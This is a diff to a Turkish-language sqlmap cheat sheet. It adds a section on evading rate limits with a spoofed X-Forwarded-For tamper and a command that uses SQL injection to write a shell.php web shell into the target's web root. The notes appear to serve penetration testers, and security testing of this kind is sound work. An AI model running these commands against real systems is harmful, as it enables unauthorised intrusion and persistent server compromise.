@@ -76,6 +76,21 @@ sqlmap -u "www.example.com/?q=test" --prefix="%'))"
 sqlmap -u "www.example.com/?q=test" --suffix="-- -"
 ```
 
+## rate limit bypass
+### x-forwarded-Host ile bypass
+**her istekde headere farklı x-forwarded-Host ekler**
+
+```bash
+sqlmap -u "www.example.com/?q=test" --tamper=xforwardedfor
+```
+
+## sqlmap ile into outfile dosya yazma
+
+
+```bash
+sqlmap -u "www.example.com/?q=test" --file-write="shell.php"   --file-dest="/var/www/html/shell.php"
+```
+
 ### Level/Risk (Tarama Hassasiyeti ve Agresiflik)
 
 SQLMap varsayılan olarak en yaygın kullanılan vektörleri ve sınırları test eder. Ancak daha karmaşık senaryolar ve korumalı sistemler için `--level` ve `--risk` seçenekleri kullanılır.
